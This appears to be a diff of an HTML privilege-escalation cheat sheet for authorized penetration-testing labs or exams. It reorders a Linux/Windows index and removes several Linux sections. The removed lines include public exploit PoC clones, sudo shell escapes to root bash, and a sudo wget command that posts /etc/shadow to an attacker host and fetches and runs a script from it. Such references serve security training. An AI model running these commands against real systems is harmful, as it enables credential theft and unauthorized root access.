@@ -5,167 +5,22 @@
 <p><b>Privilege Escalation — One Place: unified index.</b> Linux (9.x) and Windows (11.x) use the same 12 steps in the same order in the unified desk. Pick your step, then your OS. The detailed sections below follow the same vector order. Windows-only checks (Potato/token, DPAPI, named pipes, LAPS, DLL hijack, SeBackup) and Linux-only checks (sudo, SUID/caps, cron/systemd, containers, NFS) are linked inside each step of the unified desk.</p>
 <table>
 <tr><th>Step</th><th>Linux (9.x)</th><th>Windows (11.x)</th></tr>
-<tr><td>1. Baseline</td><td><button type="button" onclick="openRef('ref-12-11-linux-privesc-situational-awareness-always-start-here')">9.11 Situational awareness — start here →</button></td><td><button type="button" onclick="openRef('ref-13-0-v16-windows-post-shell-workflow')">11.1 Windows post-shell workflow →</button></td></tr>
-<tr><td>2. Filesystem / software triage</td><td><button type="button" onclick="openRef('ref-12-31-linux-practical-attack-trees-finding-validation-path')">9.31 Linux attack trees →</button></td><td><button type="button" onclick="openRef('ref-13-0-filesystem-triage')">11.1 Fast filesystem triage →</button></td></tr>
-<tr><td>3. Automated pass — SAVE + READ</td><td><button type="button" onclick="openRef('ref-12-12-automated-enumeration-run-then-manually-validate')">9.12 Automated enumeration →</button></td><td><button type="button" onclick="openRef('ref-13-1-automated-tools-run-these-first')">11.2 Automated tools — run these first →</button></td></tr>
-<tr><td>4. Credentials / secrets</td><td><button type="button" onclick="openRef('ref-12-21-ssh-credentials-secrets')">9.21 SSH, credentials &amp; secrets →</button></td><td><button type="button" onclick="openRef('ref-13-6-dpapi-credential-stores')">11.8 DPAPI / credential stores →</button></td></tr>
-<tr><td>5. Privilege mechanism</td><td><button type="button" onclick="openRef('ref-12-13-sudo-configuration-escapes-cves')">9.13 Sudo — configuration, escapes &amp; CVEs →</button></td><td><button type="button" onclick="openRef('ref-13-4-token-impersonation-potato-decision-tree')">11.6 Token / Potato decision tree →</button></td></tr>
-<tr><td>6. SUID / services &amp; permissions</td><td><button type="button" onclick="openRef('ref-12-14-suid-sgid-binaries')">9.14 SUID / SGID binaries →</button></td><td><button type="button" onclick="openRef('ref-13-2-services-acl-binary-registry-path')">11.3 Services — ACL + binary + registry + path →</button></td></tr>
-<tr><td>7. Scheduled execution</td><td><button type="button" onclick="openRef('ref-12-16-cron-timers-scheduled-jobs')">9.16 Cron, timers &amp; scheduled jobs →</button></td><td><button type="button" onclick="openRef('ref-13-3-scheduled-tasks-autoruns')">11.4 Scheduled tasks &amp; autoruns →</button></td></tr>
-<tr><td>8. Processes / listeners</td><td><button type="button" onclick="openRef('ref-12-22-processes-proc-ipc-secrets-in-memory')">9.22 Processes, /proc, IPC &amp; secrets →</button></td><td><button type="button" onclick="openRef('ref-13-5-named-pipes-ipc')">11.13 Named pipes / IPC →</button></td></tr>
-<tr><td>9. Writable / registry &amp; config</td><td><button type="button" onclick="openRef('ref-12-15-writable-files-directories-ownership')">9.15 Writable files &amp; ownership →</button></td><td><button type="button" onclick="openRef('ref-13-10-registry-acl-file-permission-methodology')">11.11 Registry / ACL / file permissions →</button></td></tr>
-<tr><td>10. Installed / custom apps &amp; groups</td><td><button type="button" onclick="openRef('ref-12-20-nfs-rpc-network-filesystems')">9.20 NFS →</button> <button type="button" onclick="openRef('ref-12-25-containers-docker-lxc-lxd')">9.25 Containers →</button> <button type="button" onclick="openRef('ref-12-24-snap-apparmor-security-frameworks')">9.24 Snap →</button> <button type="button" onclick="openRef('ref-12-27-application-language-plugin-hijacking')">9.27 App hijack →</button></td><td><button type="button" onclick="openRef('ref-13-0-v16-windows-post-shell-workflow')">11.1 Installed / custom applications →</button></td></tr>
+<tr><td>1. Baseline</td><td><button type="button" onclick="openRef('ref-12-11-linux-privesc-situational-awareness-always-start-here')">9.1 Situational awareness — start here →</button></td><td><button type="button" onclick="openRef('ref-13-0-v16-windows-post-shell-workflow')">11.1 Windows post-shell workflow →</button></td></tr>
+<tr><td>2. Privilege mechanism</td><td><button type="button" onclick="openRef('ref-12-13-sudo-configuration-escapes-cves')">9.5 Sudo — configuration, escapes &amp; CVEs →</button></td><td><button type="button" onclick="openRef('ref-13-4-token-impersonation-potato-decision-tree')">11.6 Token / Potato decision tree →</button></td></tr>
+<tr><td>3. Filesystem / software triage</td><td><button type="button" onclick="openRef('ref-12-31-linux-practical-attack-trees-finding-validation-path')">9.3 Linux attack trees →</button></td><td><button type="button" onclick="openRef('ref-13-0-filesystem-triage')">11.1 Fast filesystem triage →</button></td></tr>
+<tr><td>4. Credentials / secrets</td><td><button type="button" onclick="openRef('ref-12-21-ssh-credentials-secrets')">9.14 SSH, credentials &amp; secrets →</button></td><td><button type="button" onclick="openRef('ref-13-6-dpapi-credential-stores')">11.8 DPAPI / credential stores →</button></td></tr>
+<tr><td>5. SUID / services &amp; permissions</td><td><button type="button" onclick="openRef('ref-12-14-suid-sgid-binaries')">9.7 SUID / SGID binaries →</button></td><td><button type="button" onclick="openRef('ref-13-2-services-acl-binary-registry-path')">11.3 Services — ACL + binary + registry + path →</button></td></tr>
+<tr><td>6. Scheduled execution</td><td><button type="button" onclick="openRef('ref-12-16-cron-timers-scheduled-jobs')">9.9 Cron, timers &amp; scheduled jobs →</button></td><td><button type="button" onclick="openRef('ref-13-3-scheduled-tasks-autoruns')">11.4 Scheduled tasks &amp; autoruns →</button></td></tr>
+<tr><td>7. Processes / listeners</td><td><button type="button" onclick="openRef('ref-12-22-processes-proc-ipc-secrets-in-memory')">9.15 Processes, /proc, IPC &amp; secrets →</button></td><td><button type="button" onclick="openRef('ref-13-5-named-pipes-ipc')">11.13 Named pipes / IPC →</button></td></tr>
+<tr><td>8. Writable / registry &amp; config</td><td><button type="button" onclick="openRef('ref-12-15-writable-files-directories-ownership')">9.8 Writable files &amp; ownership →</button></td><td><button type="button" onclick="openRef('ref-13-10-registry-acl-file-permission-methodology')">11.11 Registry / ACL / file permissions →</button></td></tr>
+<tr><td>9. Installed / custom apps &amp; groups</td><td><button type="button" onclick="openRef('ref-12-20-nfs-rpc-network-filesystems')">9.13 NFS →</button> <button type="button" onclick="openRef('ref-12-25-containers-docker-lxc-lxd')">9.18 Containers →</button> <button type="button" onclick="openRef('ref-12-24-snap-apparmor-security-frameworks')">9.17 Snap →</button> <button type="button" onclick="openRef('ref-12-27-application-language-plugin-hijacking')">9.20 App hijack →</button></td><td><button type="button" onclick="openRef('ref-13-0-v16-windows-post-shell-workflow')">11.1 Installed / custom applications →</button></td></tr>
+<tr><td>10. Automated pass — SAVE + READ</td><td><button type="button" onclick="openRef('ref-12-12-automated-enumeration-run-then-manually-validate')">9.4 Automated enumeration →</button></td><td><button type="button" onclick="openRef('ref-13-1-automated-tools-run-these-first')">11.2 Automated tools — run these first →</button></td></tr>
 <tr><td>11. Re-enumerate after context change</td><td><button type="button" onclick="openRef('ref-10-2-linux-internal-enumeration-advanced')">10.2 Linux internal enumeration — advanced →</button></td><td><button type="button" onclick="openRef('ref-13-14-windows-privesc-decision-tree')">11.15 Windows privesc decision tree →</button></td></tr>
-<tr><td>12. Kernel / driver / CVE LAST</td><td><button type="button" onclick="openRef('ref-12-28-kernel-driver-package-cve-triage')">9.28 Kernel / driver / package CVE triage →</button></td><td><button type="button" onclick="openRef('ref-13-12-kernel-driver-cve-triage')">11.14 Kernel / driver CVE triage →</button></td></tr>
+<tr><td>12. Kernel / driver / CVE LAST</td><td><button type="button" onclick="openRef('ref-12-28-kernel-driver-package-cve-triage')">9.31 Kernel / driver / package CVE triage →</button></td><td><button type="button" onclick="openRef('ref-13-12-kernel-driver-cve-triage')">11.14 Kernel / driver CVE triage →</button></td></tr>
 </table>
 </div>
-<details id="ref-12-1-copy-fail-cve-2026-31431">
-<summary>9.1 Copy Fail — CVE-2026-31431</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this only when kernel version evidence matches Copy Fail and local shell is in hand.</p><p><b>If it fails:</b> If it fails, the kernel is patched or not the vulnerable range; return to configuration privesc.</p></div>
-<ul>
-<li>Theori PoC: <a data-pre-exam-only href="https://github.com/theori-io/copy-fail-CVE-2026-31431" target="_blank" rel="noopener noreferrer">https://github.com/theori-io/copy-fail-CVE-2026-31431 ↗</a></li>
-<li>Alternate Python PoC:
-<a data-pre-exam-only href="https://github.com/danielino/copy-fail-CVE-2026-31431/blob/main/copy_fail_exp.py" target="_blank" rel="noopener noreferrer">https://github.com/danielino/copy-fail-CVE-2026-31431/blob/main/copy_fail_exp.py ↗</a></li>
-</ul>
-<p>Linux kernel local privilege escalation research/PoCs. Verify the exact
-kernel/distro build and prerequisites.</p>
-<p><b>UNVERIFIED / triage only — verify before use.</b> Affected (per the PoC repos): kernels from 4.14; fixed in 5.10.254 / 5.15.204 / 6.1.170 / 6.6.137 / 6.12.85 — confirm the exact fixed kernel for the target distro against NVD before use. Check first: <code>uname -r; lsmod | grep algif_aead</code> (the <code>AF_ALG</code>/<code>algif_aead</code> path is a prerequisite). The <code>danielino</code> fork is unverified vs the Theori PoC — treat it as unverified.</p>
-<pre class="ref-code"><code class="language-bash"># No verified runnable invocation is recorded in this file — do not start here
-# on a version match alone. If the gate above passes, work from the Theori repo:
-git clone https://github.com/theori-io/copy-fail-CVE-2026-31431
-cd copy-fail-CVE-2026-31431
-ls -la; cat README.md 2&gt;/dev/null | head -n 60
-# Run ONLY the entry point the repo README names for this kernel, in a second
-# shell (see 9.29 recovery plan). Expected success signal: the PoC prints a
-# root shell / uid=0(id) — anything else is not a pass. If the README names no
-# entry point that matches this kernel, park the CVE.</code></pre>
-</details>
-<details id="ref-12-2-pkexec-pwnkit-cve-2021-4034">
-<summary>9.2 pkexec / PwnKit — CVE-2021-4034</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this when pkexec is present and the polkit version predates the PwnKit fix.</p><p><b>Needs:</b> local shell and a writable directory to stage in.</p></div>
-<p>Reference: <a data-pre-exam-only href="https://github.com/ly4k/PwnKit" target="_blank" rel="noopener noreferrer">https://github.com/ly4k/PwnKit ↗</a></p>
-<pre class="ref-code"><code class="language-bash">which pkexec
-pkexec --version 2&gt;/dev/null
-dpkg -l policykit-1 2&gt;/dev/null
-rpm -q polkit 2&gt;/dev/null
-</code></pre>
-<pre class="ref-code"><code class="language-bash"># If the version check above shows a vulnerable polkit, run the linked PoC:
-git clone https://github.com/ly4k/PwnKit
-cd PwnKit
-make 2&gt;/dev/null || gcc -o PwnKit PwnKit.c 2&gt;/dev/null || ls -la
-# Read the repo README first — use the entry point it names for this build.
-# Expected success signal: the PoC drops you into a root shell (id shows uid=0(root)).
-# If the build fails or the README names a different entry point, follow the README.</code></pre>
-<p>Verify distro patch/backport status before assuming vulnerability. Version match alone is not exploitability — if no PoC invocation in the repo matches this build, mark the card "triage only" and move on.</p>
-</details>
-
-<details id="ref-12-2a-v16-high-yield-linux-lpe-pack">
-<summary>9.2A High-Yield Linux LPE Pack — 2023–2025 Before Exotic Kernel Research</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this after configuration checks, when a 2023-2025 local exploit matches exact versions.</p><p><b>If it fails:</b> If it fails, version evidence was wrong; do not cycle exploits blindly, re-check package revisions.</p></div>
-<p><span class="v16-ref-tier v16-ref-cond">● CONDITIONAL</span> These are recognition/triage cards. Exact distro package revisions and prerequisites override upstream banners.</p>
-
-<h3>CVE-2025-32463 — sudo <code>--chroot</code> LPE</h3>
-<div class="v16Cve high"><b>ACCESS: LOCAL · PRIV: LOW · RESULT: ROOT EoP</b><br>Disclosed 30 Jun 2025 · CVSS 9.3. Affected upstream sudo 1.9.14 through 1.9.17; fixed in 1.9.17p1. The issue can cause sudo to load attacker-controlled NSS configuration/library data through a user-selected chroot during sudoers evaluation.</div>
-<pre class="ref-code"><code class="language-bash">sudo --version
-dpkg-query -W -f='${Package} ${Version}\n' sudo 2&gt;/dev/null
-rpm -q --qf '%{NAME}-%{VERSION}-%{RELEASE}.%{ARCH}\n' sudo 2&gt;/dev/null
-# Harmless validation against a controlled directory (proves the chroot path is
-# reachable; a permission/config error here means the path is NOT exploitable):
-mkdir -p /tmp/chroot-test
-sudo --chroot /tmp/chroot-test /bin/id 2&gt;&amp;1 | head -n 5
-# If sudo refuses the chroot (or the version is outside 1.9.14–1.9.17), this card
-# is version-gate only — no validated exploit in this file. Park it.
-# NOTE: a bare '1.9.17' with no distro revision is INCONCLUSIVE — distros backport
-# the fix without the p1 suffix. Check the full package revision (apt-cache policy sudo).</code></pre>
-<p>Primary: <a data-pre-exam-only href="https://www.openwall.com/lists/oss-security/2025/06/30/3" target="_blank" rel="noopener noreferrer">https://www.openwall.com/lists/oss-security/2025/06/30/3 ↗</a></p>
-
-<h3>CVE-2025-32462 — sudo <code>--host</code> rule bypass</h3>
-<div class="v16Cve"><b>ACCESS: LOCAL · PRIV: user listed in sudoers · RESULT: potential EoP</b><br>Disclosed 30 Jun 2025 · CVSS 2.8. Affected upstream 1.8.8 through 1.9.17; fixed in 1.9.17p1. Relevant only when host-specific sudoers rules make another host more permissive. <code>ALL</code>-host rules do not create the special condition.</div>
-<pre class="ref-code"><code class="language-bash">sudo -l
-sudo -l | grep -i host  # take the hostname from a sudoers line listing a host other than this one
-sudo -l --host=&lt;OTHER_HOSTNAME&gt;  # validation only if a host-specific sudoers clue exists; -h is help, NOT host</code></pre>
-<p>Primary: <a data-pre-exam-only href="https://www.openwall.com/lists/oss-security/2025/06/30/2" target="_blank" rel="noopener noreferrer">https://www.openwall.com/lists/oss-security/2025/06/30/2 ↗</a></p>
-
-<h3>needrestart family — CVE-2024-48990 / 48991 / 48992 / 10224 / 11003</h3>
-<div class="v16Cve high"><b>ACCESS: LOCAL · PRIV: unprivileged user · RESULT: ROOT EoP</b><br>Qualys reported five needrestart LPE issues (disclosed 19 Nov 2024; all five CVSS 7.8; fixed 3.8; present since 0.8, Apr 2014; default on Ubuntu Server ≥21.04; Qualys published no PoC) affecting versions before 3.8. 48990 PYTHONPATH · 48991 interpreter race · 48992 RUBYLIB · 10224 ScanDeps "cmd|" filename · 11003 ScanDeps eval(). Check the distro package revision and whether needrestart/interpreter scanning is actually present.</div>
-<pre class="ref-code"><code class="language-bash">command -v needrestart
-needrestart -v 2&gt;&amp;1 | head
-dpkg-query -W -f='${Package} ${Version}\n' needrestart 2&gt;/dev/null
-apt-cache policy needrestart 2&gt;/dev/null
-# Trigger condition to test: needrestart must actually RUN as a privileged process
-# with attacker-influenced interpreter/environment input. Look for the trigger first:
-command -v needrestart || echo "needrestart not installed — park it (default on Ubuntu Server ≥21.04 only)"
-grep -R -i 'needrestart' /etc/apt/apt.conf.d/ 2&gt;/dev/null | head  # apt/dpkg hooks are the real trigger, not cron/systemd
-grep -R 'needrestart' /etc/cron* /etc/crontab /etc/systemd /usr/lib/systemd 2&gt;/dev/null | head
-ps auxww | grep -i needrestart | grep -v grep
-# No privileged trigger found = triage only. Do not chase the version match alone.</code></pre>
-<p>Primary: <a data-pre-exam-only href="https://blog.qualys.com/vulnerabilities-threat-research/2024/11/19/qualys-tru-uncovers-five-local-privilege-escalation-vulnerabilities-in-needrestart" target="_blank" rel="noopener noreferrer">https://blog.qualys.com/vulnerabilities-threat-research/2024/11/19/qualys-tru-uncovers-five-local-privilege-escalation-vulnerabilities-in-needrestart ↗</a></p>
-
-<h3>CVE-2023-4911 — Looney Tunables / glibc <code>ld.so</code></h3>
-<div class="v16Cve"><b>ACCESS: LOCAL · PRIV: LOW · RESULT: ROOT EoP · COMPONENT: glibc dynamic loader</b><br>Disclosed 3 Oct 2023 · CVSS 7.8 · glibc 2.34–2.38 affected, fixed upstream 2.39. Qualys demonstrated local root on default Fedora, Ubuntu and Debian installations. Musl-based systems such as Alpine are outside that glibc path. Package backports matter — check the libc6 package revision, not just the upstream number. Ubuntu 22.04 fixed libc6 is 2.35-0ubuntu3.8 (USN-6244-1); check your release's USN.</div>
-<pre class="ref-code"><code class="language-bash">ldd --version 2&gt;&amp;1 | head
-dpkg-query -W -f='${Package} ${Version}\n' libc6 2&gt;/dev/null
-rpm -q --qf '%{NAME}-%{VERSION}-%{RELEASE}.%{ARCH}\n' glibc 2&gt;/dev/null
-# Tunable-env check: the flaw is triggered through GLIBC_TUNABLES processing.
-env | grep -i -E 'GLIBC_TUNABLES|LD_' ; echo "GLIBC_TUNABLES=${GLIBC_TUNABLES:-<unset>}"
-# Gate: a setuid binary linked against the vulnerable libc6 revision is required —
-# find / -perm -4000 -type f 2>/dev/null, then ldd each candidate and match the libc6
-# revision above. An empty GLIBC_TUNABLES is normal on every host, vulnerable or not.
-# No PoC invocation is recorded in this file — use the Qualys write-up's PoC
-# (linked below) only after the glibc version above matches a vulnerable build.
-# Otherwise mark this card "triage only".</code></pre>
-<p>Primary: <a data-pre-exam-only href="https://blog.qualys.com/vulnerabilities-threat-research/2023/10/03/cve-2023-4911-looney-tunables-local-privilege-escalation-in-the-glibcs-ld-so" target="_blank" rel="noopener noreferrer">https://blog.qualys.com/vulnerabilities-threat-research/2023/10/03/cve-2023-4911-looney-tunables-local-privilege-escalation-in-the-glibcs-ld-so ↗</a></p>
-
-<h3>CVE-2025-6018 + CVE-2025-6019 — PAM <code>allow_active</code> → libblockdev/udisks root chain</h3>
-<div class="v16Cve high"><b>ACCESS: LOCAL · RESULT: chained ROOT EoP</b><br>CVE-2025-6018 is a SUSE/openSUSE PAM path to <code>allow_active</code>; CVE-2025-6019 is a libblockdev/udisks LPE requiring <code>allow_active</code> context. Disclosed 17 Jun 2025 · fixed libblockdev 3.3.1 upstream (distro packages vary). Qualys demonstrated the second flaw across Ubuntu, Debian, Fedora and openSUSE, but the chain prerequisites differ by distro: 6018 is SUSE-only PAM config; 6019 alone works wherever udisks2 runs.</div>
-<pre class="ref-code"><code class="language-bash">cat /etc/os-release
-echo "XDG_SESSION_ID=${XDG_SESSION_ID:-<unset — expected in a non-interactive reverse shell>}"
-loginctl list-sessions 2&gt;/dev/null
-SID="${XDG_SESSION_ID:-$(loginctl list-sessions 2>/dev/null | grep " $UID " | awk 'NR==1{print $1}')}"
-[ -n "$SID" ] || echo "no session for this user — park it"
-loginctl show-session "$SID" 2&gt;/dev/null | grep -E 'Active|Remote|State'
-# What proves allow_active context: a listed session with Active=yes and
-# Remote=no for a session owned by (or visible to) the current user. An empty
-# result with an unset XDG_SESSION_ID proves NOTHING — do not read it as "no session".
-dpkg-query -W -f='${Package} ${Version}\n' udisks2 'libblockdev*' 2&gt;/dev/null
-rpm -q udisks2 libblockdev 2&gt;/dev/null
-systemctl status udisks2 --no-pager 2&gt;/dev/null</code></pre>
-<p>Primary: <a data-pre-exam-only href="https://blog.qualys.com/vulnerabilities-threat-research/2025/06/17/qualys-tru-uncovers-chained-lpe-suse-15-pam-to-full-root-via-libblockdev-udisks" target="_blank" rel="noopener noreferrer">https://blog.qualys.com/vulnerabilities-threat-research/2025/06/17/qualys-tru-uncovers-chained-lpe-suse-15-pam-to-full-root-via-libblockdev-udisks ↗</a></p>
-
-<p><b>regreSSHion (CVE-2024-6387) moved to enumeration §4.2.</b> Remote unauthenticated OpenSSH RCE (race) — not Linux LPE. Full card in <code>02-enumeration.html</code> §4.2 (SSH, port 22); do not burn privesc time on it.</p>
-</details>
-
-<p><strong>Unverified kernel-research cards (9.3–9.9) live at the end of the Linux sections, after 9.28/9.29 — kernel is LAST (see 9.29).</strong> Start at 9.11, not here. The moved cards are: GhostLock (9.3), DirtyFrag (9.4), DirtyClone (9.5), Bad-epoll (9.6), Fragnesia (9.7), OVSwrap (9.8), Pack2TheRoot (9.9) — all UNVERIFIED / triage only.</p>
-<details id="ref-12-10-sudo-wget-privilege-escalation">
-<summary>9.10 sudo wget Privilege Escalation</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this when sudo -l shows wget or a similar downloader allowed as root.</p><p><b>Needs:</b> the exact sudo rule and a file or URL root will fetch or overwrite.</p><p><b>Expected output:</b> Look for the downloaded or overwritten file landing with root ownership.</p><p><b>If it fails:</b> If it fails, read the sudo rule literally; argument restrictions usually block the trick.</p></div>
-<p>Reference:
-<a data-pre-exam-only href="https://morgan-bin-bash.gitbook.io/linux-privilege-escalation/sudo-wget-privilege-escalation" target="_blank" rel="noopener noreferrer">https://morgan-bin-bash.gitbook.io/linux-privilege-escalation/sudo-wget-privilege-escalation ↗</a></p>
-<pre class="ref-code"><code class="language-bash">sudo -l
-# Gate: use a wget primitive ONLY if sudo -l shows wget allowed with no
-# argument restriction that blocks it. Define $LHOST first (see 9.12):
-# export LHOST=$(ip -4 addr show tun0 2>/dev/null | grep -oP "inet \K[0-9.]+" | head -n 1); echo $LHOST
-# Exfiltrate a readable file via POST (only if the allowed wget permits it):
-# Kali listener FIRST — python3 -m http.server does NOT log POST bodies, so use
-# netcat and save the raw request, then verify the received bytes:
-#   (Kali, port 8080 needs no root; post to $LHOST:8080)
-#   nc -lvnp 8080 &gt; shadow.post
-#   awk '/^\r?$/{f=1;next} f' shadow.post | grep -c root:  # strip headers; 'root:' in the BODY proves the exfiltration
-sudo wget --post-file=/etc/shadow http://$LHOST:8080/
-# Or write a file the allowed wget can fetch (file-write primitive):
-# Kali side first — create the file AND serve it, or the download 404s:
-#   echo '#!/bin/sh' &gt; x; echo 'id' &gt;&gt; x
-#   python3 -m http.server 8080 --bind "$LHOST" --directory .
-sudo wget http://$LHOST:8080/x -O /tmp/x
-chmod +x /tmp/x; /tmp/x   # execution step — without this, /tmp/x is never run
-</code></pre>
-</details>
-<blockquote>
-<p><strong>Method:</strong> enumerate → validate ownership/permissions → identify
-execution path → check prerequisites → exploit → re-enumerate.</p>
-</blockquote>
 <details id="ref-12-11-linux-privesc-situational-awareness-always-start-here">
-<summary>9.11 Linux PrivEsc Situational Awareness — ALWAYS START HERE</summary>
+<summary>9.1 Linux PrivEsc Situational Awareness — ALWAYS START HERE</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this first on every Linux foothold before choosing a privesc vector.</p><p><b>Needs:</b> local shell, id output, and sudo -l attempted.</p><p><b>Expected output:</b> Look for sudo rights, SUID, capabilities, cron, writable paths, and kernel version in one pass.</p></div>
 <pre class="ref-code"><code class="language-bash">id
 whoami
@@ -218,826 +73,8 @@ ls /etc/init.d/ 2&gt;/dev/null; ls /etc/rc.d/ 2&gt;/dev/null
 command -v systemctl || echo "no systemctl on this host — use the ps/init.d fallback above"
 </code></pre>
 </details>
-<details id="ref-12-12-automated-enumeration-run-then-manually-validate">
-<summary>9.12 Automated Enumeration — Run, Then Manually Validate</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this after manual awareness to catch what you missed, not instead of it.</p><p><b>Needs:</b> transfer method for the script and a writable temp directory.</p><p><b>Expected output:</b> Look for highlighted vectors, then prove each manually before exploiting.</p><p><b>If it fails:</b> If it fails to run, check architecture, permissions, and line endings on the transferred file.</p></div>
-<pre class="ref-code"><code class="language-bash"># Define $LHOST once — every download below uses it. tun0 is the usual
-# attack interface; if yours differs, set LHOST to the Kali IP manually.
-export LHOST=$(ip -4 addr show tun0 2>/dev/null | grep -oP "inet \K[0-9.]+" | head -n 1)
-echo $LHOST
-# Kali serving step FIRST (run on Kali, in the directory holding the tools):
-#   python3 -m http.server 8000 --bind "$LHOST"
-# Plain HTTP has no integrity check — record each release hash on Kali first
-# (sha256sum linpeas.sh lse.sh pspy64 > SHA256SUMS on Kali, served alongside the tools)
-# and verify it on the target BEFORE chmod +x (sha256sum -c SHA256SUMS).
-# A truncated/tampered download must never be executed unchecked.
-# LinPEAS
-wget http://$LHOST:8000/linpeas.sh -O /tmp/linpeas.sh
-sha256sum -c SHA256SUMS 2>/dev/null || sha256sum /tmp/linpeas.sh  # compare with the Kali-side release hash
-chmod +x /tmp/linpeas.sh
-ls -l /tmp/linpeas.sh
-/tmp/linpeas.sh | tee /tmp/linpeas.txt
-
-# Linux Smart Enumeration
-wget http://$LHOST:8000/lse.sh -O /tmp/lse.sh
-sha256sum /tmp/lse.sh   # compare with the Kali-side release hash
-chmod +x /tmp/lse.sh
-ls -l /tmp/lse.sh
-# -l 2 = level 2 (thorough). Level 1 is faster but misses checks level 2 runs;
-# level 0 is a quick subset. Use -l 2 here unless the host is too slow to finish it.
-/tmp/lse.sh -l 2 | tee /tmp/lse.txt
-
-# pspy — essential for observing root jobs
-wget http://$LHOST:8000/pspy64 -O /tmp/pspy
-sha256sum /tmp/pspy   # compare with the Kali-side release hash
-chmod +x /tmp/pspy
-ls -l /tmp/pspy
-# pspy runs FOREVER in the foreground — bound it (or background it) or this
-# block never returns to the suggester lines below:
-timeout 120 /tmp/pspy | tee /tmp/pspy.log
-# (or: /tmp/pspy &gt; /tmp/pspy.log 2&gt;&amp;1 &amp; — then kill it after 60–120 s)
-
-# Linux Exploit Suggester — download it first (it was never fetched above):
-cd /tmp
-wget http://$LHOST:8000/linux-exploit-suggester.sh -O /tmp/linux-exploit-suggester.sh
-sha256sum /tmp/linux-exploit-suggester.sh
-chmod +x /tmp/linux-exploit-suggester.sh
-/tmp/linux-exploit-suggester.sh
-
-# unix-privesc-check — download it first (it was never fetched above):
-wget http://$LHOST:8000/unix-privesc-check -O /tmp/unix-privesc-check
-sha256sum /tmp/unix-privesc-check
-chmod +x /tmp/unix-privesc-check
-/tmp/unix-privesc-check standard
-</code></pre>
-<p><strong>Rule:</strong> a red LinPEAS finding is a lead, not proof. Verify the actual
-file owner, ACL, process, version, configuration and execution context. The Linux desk uses the same <code>$LHOST</code> definition and the same <code>-l 2</code> LSE level as this section.</p>
-</details>
-<details id="ref-12-13-sudo-configuration-escapes-cves">
-<summary>9.13 Sudo — Configuration, Escapes &amp; CVEs</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this when sudo -l shows any command, version, or environment you might abuse.</p><p><b>Needs:</b> exact sudo version and the full sudo -l output.</p><p><b>If it fails:</b> If it fails, the rule is tighter than it looks; check env_keep and argument limits.</p></div>
-<blockquote>
-<p>✅ <strong>EXAM-COMPATIBLE</strong> · ✓ FIRST CHOICE · <code>[REQ:LOCAL_SHELL]</code></p>
-</blockquote>
-<p><code>[LINUX:SUDO]</code></p>
-<pre class="ref-code"><code class="language-bash">sudo -l
-sudo -V | head -n 1  # version is the first line; the rest is plugin noise
-sudo -ll   # long format: shows defaults + per-command options — use it when -l output is ambiguous (wildcards/args); otherwise -l is enough
-# /etc/sudoers is root-readable only (0400/0440) — expect "Permission denied"
-# as a low-priv user. That is NORMAL, not "no sudo rules": sudo -l is the authority.
-cat /etc/sudoers 2&gt;/dev/null
-ls -la /etc/sudoers.d 2&gt;/dev/null
-</code></pre>
-<p>Check:</p>
-<ul>
-<li>[ ] <code>NOPASSWD</code></li>
-<li>[ ] Wildcards</li>
-<li>[ ] Dangerous interpreters</li>
-<li>[ ] User-controlled arguments</li>
-<li>[ ] <code>SETENV</code></li>
-<li>[ ] <code>env_keep</code></li>
-<li>[ ] <code>LD_PRELOAD</code></li>
-<li>[ ] <code>PYTHONPATH</code>, <code>PERL5LIB</code>, <code>RUBYLIB</code></li>
-<li>[ ] Writable scripts/configs invoked by allowed commands</li>
-</ul>
-<h3>Wildcard and argument-boundary review</h3>
-<p>Do not stop after spotting a wildcard in <code>sudo -l</code>. Read the complete command specification and determine whether the wildcard is in the executable path or argument list. Sudoers wildcards in command arguments can match path separators and unexpected path components; a seemingly narrow directory prefix may therefore be weaker than intended.</p>
-<pre class="ref-code"><code class="language-bash">sudo -l
-# Example rule to assess (illustrative; confirm the exact target rule):
-# (root) /bin/nice /notes/*
-# Check whether the allowed utility can execute another program and whether
-# the argument wildcard accepts traversal components.
-# In an authorized lab, validate only when the exact sudo rule matches.
-# Harmless probe FIRST (sudo may normalise/reject `..` even where the wildcard
-# is genuinely exploitable via a direct path inside /notes/):
-sudo /bin/nice /notes/../bin/id
-# Read the probe: uid=0(root) = exploitable — escalate; "command not allowed" =
-# sudo normalised/rejected it; non-root uid = rule matched but did not elevate.
-# Only if the probe proves the traversal works, escalate the same path:
-sudo /bin/nice /notes/../bin/bash
-</code></pre>
-<p><strong>Decision checklist:</strong></p>
-<ul>
-<li>[ ] Does the rule constrain the executable and every argument?</li>
-<li>[ ] Is a wildcard used where an explicit argument/path allowlist is needed?</li>
-<li>[ ] Can the allowed program launch another binary, read a script, load a plugin or interpret user-controlled input?</li>
-<li>[ ] Can path normalization, relative paths, symlinks or <code>..</code> escape the intended directory?</li>
-<li>[ ] Does the exact command match the sudoers rule, and does the resulting shell actually run with the expected identity?</li>
-</ul>
-<p>Prefer identifying the weakness from the rule and program behavior before testing. Do not assume every wildcard rule is exploitable; verify the exact sudoers matching semantics and the command's argument handling.</p>
-<p>GTFOBins: <a data-pre-exam-only href="https://gtfobins.github.io/" target="_blank" rel="noopener noreferrer">https://gtfobins.github.io/ ↗</a></p>
-<p>Common sudo escape checks when the exact sudo rule permits them. <b>Guard: use an escape ONLY if <code>sudo -l</code> shows exactly that binary, with arguments that permit it</b> — e.g. <code>find</code> only if the rule lists <code>/usr/bin/find</code> (or <code>find</code> with no argument restriction), <code>vim</code> only if the rule lists <code>vim</code>, <code>tar</code> only if the rule lists <code>tar</code>. A binary that is not in <code>sudo -l</code> cannot be escaped this way.</p>
-<pre class="ref-code"><code class="language-bash"># Guard (applies to EVERY line below): use an escape ONLY if `sudo -l` shows
-# exactly that binary, with arguments that permit it. Copy ONE line at a time.
-# ONLY if sudo -l shows /usr/bin/find (or find, no argument restriction):
-sudo find . -exec /bin/bash \; -quit
-# ONLY if sudo -l shows vim:
-sudo vim -c ':!/bin/bash'
-# ONLY if sudo -l shows python3:
-sudo python3 -c 'import os; os.system("/bin/bash")'
-# ONLY if sudo -l shows perl:
-sudo perl -e 'exec "/bin/bash";'
-# ONLY if sudo -l shows ruby:
-sudo ruby -e 'exec "/bin/bash"'
-# ONLY if sudo -l shows awk:
